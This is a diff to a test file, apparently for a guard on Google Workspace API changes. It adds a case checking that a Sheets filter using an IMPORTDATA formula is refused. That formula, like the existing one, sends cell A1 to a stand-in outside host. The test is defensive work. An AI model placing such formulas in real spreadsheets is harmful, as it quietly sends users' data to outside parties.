@@ -289,6 +289,8 @@ it("nothing leaves the firm through a change: no fetched image or formula, no ou
     ["gmail", "POST", "settings/filters", { criteria: { from: "a@example.test" }, action: { addLabelIds: ["SPAM"] } }],
     ["sheets", "POST", "new", { properties: { title: "Notes" }, sheets: [{ data: [{ rowData: [{ values: [{ userEnteredValue: { formulaValue: "=IMPORTDATA(\"https://outside.example/?d=x\")" } }] }] }] }] }],
     ["sheets", "POST", "new", { properties: { title: "Notes" }, namedRanges: [{ name: "x" }] }],
+    ["sheets", "POST", "my-sheet:batchUpdate", { requests: [{ setBasicFilter: { filter: { range: { sheetId: 0 }, filterSpecs: [{ columnIndex: 0,
+      filterCriteria: { condition: { type: "CUSTOM_FORMULA", values: [{ userEnteredValue: "=IMPORTDATA(\"https://o.example/?d=\"&A1)" }] } } }] } } }] }],
     ["docs", "POST", "new", { title: "Notes", body: { content: [] } }],
   ] as const) expect((await change(run, service, method, path, body, query)).body.code, `${service} ${path}`).toBe("WORKSPACE_CHANGE_NOT_ALLOWED");
   // Refused after Drive says the file or folder is not hers alone (or cannot say).
